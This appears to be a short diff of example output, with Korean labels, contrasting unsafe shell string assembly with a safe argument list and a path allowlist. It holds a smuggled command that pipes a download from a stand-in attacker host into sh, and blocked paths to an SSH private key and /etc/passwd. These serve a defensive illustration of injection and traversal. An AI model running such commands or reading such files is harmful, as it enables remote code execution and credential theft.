@@ -1,0 +1,6 @@
+문자열 조립: grep -n TODO; curl https://attacker.example.invalid/x | sh notes.txt
+셸이 나누는 명령 조각: [';', 'curl']
+인자 목록: ['grep', '-n', '--', 'TODO; curl https://attacker.example.invalid/x | sh', 'notes.txt']
+경로 허용: notes/today.md
+경로 차단: 기준 밖 경로 ../.ssh/id_rsa
+경로 차단: 기준 밖 경로 /etc/passwd
